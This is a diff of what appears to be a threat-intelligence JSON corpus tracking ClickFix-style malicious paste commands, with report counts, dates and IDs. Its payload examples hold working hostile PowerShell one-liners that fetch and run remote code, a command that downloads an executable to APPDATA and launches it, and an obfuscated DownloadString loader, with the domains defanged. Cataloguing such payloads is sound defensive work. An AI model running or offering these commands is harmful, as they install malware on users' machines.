@@ -373,13 +373,10 @@
   {
     "Pattern": "IRM <URL> | IEX",
     "DistinctPayloadCount": 9,
-    "ReportCount": 62,
-    "FirstSeen": "2026-11-24T18:24:09.780000+00:00",
+    "ReportCount": 59,
+    "FirstSeen": "2026-11-24T18:47:12.299000+00:00",
     "LastSeen": "2026-12-01T16:57:30.819000+00:00",
     "ReportIds": [
-      "cmwv0xasy09ws0nmlu6n6b9bj",
-      "cmwv13k540a270nmlwilsz750",
-      "cmwv192j40a6w0nmlj896hnz4",
       "cmwv1qxno0ayg0nmlh2cufokm",
       "cmwv2cuv40c5y0nmllc3forq5",
       "cmwv2dt510c780nmllwpk3z4p",
@@ -522,12 +519,10 @@
   {
     "Pattern": "(irm '<URL>' -UserAgent 'WUA/<WUA_ID>' -Headers @{'X-WUA'='<WUA_ID>'})|iex",
     "DistinctPayloadCount": 3,
-    "ReportCount": 8,
-    "FirstSeen": "2026-11-24T18:20:46.379000+00:00",
+    "ReportCount": 6,
+    "FirstSeen": "2026-11-24T19:19:53.153000+00:00",
     "LastSeen": "2026-11-29T22:24:00.070000+00:00",
     "ReportIds": [
-      "cmwv0sxv609o70nml2djvoj24",
-      "cmwv0uysm09pl0nml2qyjtgak",
       "cmwv2wyn60cpr0nmlweo0e7wl",
       "cmwvvs4jb0ftx0nml55lbp5mi",
       "cmwwq0pjk06lv0oml745rpk3x",
@@ -650,11 +645,10 @@
   {
     "Pattern": "powershell -w h \"iex(irm \\'fingerprint-veri.info/d8fc26fb3c8ae49a\\'); Start-Sleep -Seconds 30\"; exit",
     "DistinctPayloadCount": 1,
-    "ReportCount": 8,
-    "FirstSeen": "2026-11-24T18:33:06.136000+00:00",
+    "ReportCount": 7,
+    "FirstSeen": "2026-11-25T19:54:28.002000+00:00",
     "LastSeen": "2026-12-01T07:01:55.040000+00:00",
     "ReportIds": [
-      "cmwv18snu0a6b0nmlpoa09xzd",
       "cmwwjla6o00hi0omls2saar36",
       "cmwwrflwh07q50omlekf5zm7a",
       "cmwxoht2w0fc80oml53cyksew",
@@ -665,23 +659,6 @@
     ],
     "PayloadExamples": [
       "powershell -w h \"iex(irm \\'fingerprint-veri[.]info/d8fc26fb3c8ae49a\\'); Start-Sleep -Seconds 30\"; exit"
-    ]
-  },
-  {
-    "Pattern": "$p=\"$env:APPDATA\\uni2\\Beautifull.exe\"; New-Item (Split-Path $p) -ItemType Directory -Force | Out-Null; curl.exe -fsL -o \"$p\" \"<URL>\"; if (Test-Path $p) { Start-Process $p }; exit",
-    "DistinctPayloadCount": 1,
-    "ReportCount": 5,
-    "FirstSeen": "2026-11-24T18:03:33.186000+00:00",
-    "LastSeen": "2026-12-01T02:59:15.124000+00:00",
-    "ReportIds": [
-      "cmwv06sn108z90nmllnm9vbl9",
-      "cmwv0ke1j09ge0nml7qoagfb9",
-      "cmwyq2eaq0i5q0omljvzkejxo",
-      "cmx42sqse0cf40omlkoxaiu2g",
-      "cmx43ytie0e0l0omlok1sk4lg"
-    ],
-    "PayloadExamples": [
-      "$p=\"$env:APPDATA\\uni2\\Beautifull.exe\"; New-Item (Split-Path $p) -ItemType Directory -Force | Out-Null; curl.exe -fsL -o \"$p\" \"https://woodland-furniture[.]com\"; if (Test-Path $p) { Start-Process $p }; exit"
     ]
   },
   {
@@ -698,6 +675,21 @@
     ],
     "PayloadExamples": [
       "try{iwr https://hotelcapodistella-elba[.]com/KpV >$null}catch{};iex(irm ocaoaooaevcian[.]com/h);exit"
+    ]
+  },
+  {
+    "Pattern": "$p=\"$env:APPDATA\\uni2\\Beautifull.exe\"; New-Item (Split-Path $p) -ItemType Directory -Force | Out-Null; curl.exe -fsL -o \"$p\" \"<URL>\"; if (Test-Path $p) { Start-Process $p }; exit",
+    "DistinctPayloadCount": 1,
+    "ReportCount": 3,
+    "FirstSeen": "2026-11-27T08:31:16.530000+00:00",
+    "LastSeen": "2026-12-01T02:59:15.124000+00:00",
+    "ReportIds": [
+      "cmwyq2eaq0i5q0omljvzkejxo",
+      "cmx42sqse0cf40omlkoxaiu2g",
+      "cmx43ytie0e0l0omlok1sk4lg"
+    ],
+    "PayloadExamples": [
+      "$p=\"$env:APPDATA\\uni2\\Beautifull.exe\"; New-Item (Split-Path $p) -ItemType Directory -Force | Out-Null; curl.exe -fsL -o \"$p\" \"https://woodland-furniture[.]com\"; if (Test-Path $p) { Start-Process $p }; exit"
     ]
   },
   {
@@ -729,20 +721,6 @@
     ]
   },
   {
-    "Pattern": "...' \"' + escapeCmdExeQuotedArg(APPS_SCRIPT_URL) + '\"'; // Wrap in cmd.exe /c \"...\" with CMD-style doubled quotes so paste works // in both CMD and PowerShell...",
-    "DistinctPayloadCount": 1,
-    "ReportCount": 2,
-    "FirstSeen": "2026-11-24T18:22:42.950000+00:00",
-    "LastSeen": "2026-11-26T11:09:20.516000+00:00",
-    "ReportIds": [
-      "cmwv0vfsi09qb0nmlg1r9m23j",
-      "cmwxg9tj90et40oml99nbobpa"
-    ],
-    "PayloadExamples": [
-      "...' \"' + escapeCmdExeQuotedArg(APPS_SCRIPT_URL) + '\"'; // Wrap in cmd.exe /c \"...\" with CMD-style doubled quotes so paste works // in both CMD and PowerShell..."
-    ]
-  },
-  {
     "Pattern": "$close_btn_html='<svg class=\"eae-close\" style=\"-webkit-mask-image: url('+m(t.pop_icon.value.url)+\"); mask-image: url(\"+m(t.pop_icon.value.url)+'); \"></svg>'):$close_btn_html='<i class=\"eae-close '+m(t.pop_icon.value)+'\"> </i>',e(x).eaePopup({type:\"inline\",midClick:!0,mainClass:\"eae-coupon-popup eae-popup  eae-cc-\"+S,closeMarkup:$close_btn_html,closeBtnInside:\"yes\"==t.btn_in_out,callbacks:{beforeOpen:function(){\"\"!=t.effect&&(",
     "DistinctPayloadCount": 1,
     "ReportCount": 1,
@@ -766,6 +744,19 @@
     ],
     "PayloadExamples": [
       "$kh='htt...\n...101, 108, 108, 46, 101, 120, 101, 32, 45, 119, 32, 104, 32, 45, 110, 111, 112, 32, 45, 99, 32], // powershell.exe -w h -nop -c [34, 36, 107, 104, 61, 39, 104, 116, 116, 112, 39, 43, 39, 115, 39, 59], // \"$kh='htt...\n...101, 108, 108, 46, 101, 120, 101, 32, 45, 119, 32, 104, 32, 45, 110, 111, 112, 32, 45, 99, 32], // powershell.exe -w h -nop -c [34, 36, 107, 104, 61, 39, 104, 116, 116, 112, 39, 43, 39, 115, 39, 59], // \"$kh='htt...\n...a) { window.clipboardData.setData('Text', command); } }); <!-- clickfix-observer-corpus --> powershell.exe -w h -nop -c \"$kh='http'+'s';\"$b=':'+'//'+'alababababa'+'.'+'cloud'+'/';\"$c='cVG'+'vQi'+'o6'+'.txt'...\n...Net.','Web','Client';\"$rf=New-Object ($i);$kj=$rf.('Download'+'String')($om);Invoke-Expression $kj\" powershell.exe -w h -nop -c \"$kh='http'+'s';\"$b=':'+'//'+'alababababa'+'.'+'cloud'+'/';\"$c='cVG'+'vQi'+'o6'+'.txt'...\n...Net.','Web','Client';\"$rf=New-Object ($i);$kj=$rf.('Download'+'String')($om);Invoke-Expression $kj\" powershell.exe -w h -nop -c powershell.exe -w h -nop -c \"$kh='http'+'s';\"$b=':'+'//'+'alababababa'+'.'+'cloud'+'/'...\n...w-Object ($i);$kj=$rf.('Download'+'String')($om);Invoke-Expression"
+    ]
+  },
+  {
+    "Pattern": "...' \"' + escapeCmdExeQuotedArg(APPS_SCRIPT_URL) + '\"'; // Wrap in cmd.exe /c \"...\" with CMD-style doubled quotes so paste works // in both CMD and PowerShell...",
+    "DistinctPayloadCount": 1,
+    "ReportCount": 1,
+    "FirstSeen": "2026-11-26T11:09:20.516000+00:00",
+    "LastSeen": "2026-11-26T11:09:20.516000+00:00",
+    "ReportIds": [
+      "cmwxg9tj90et40oml99nbobpa"
+    ],
+    "PayloadExamples": [
+      "...' \"' + escapeCmdExeQuotedArg(APPS_SCRIPT_URL) + '\"'; // Wrap in cmd.exe /c \"...\" with CMD-style doubled quotes so paste works // in both CMD and PowerShell..."
     ]
   },
   {
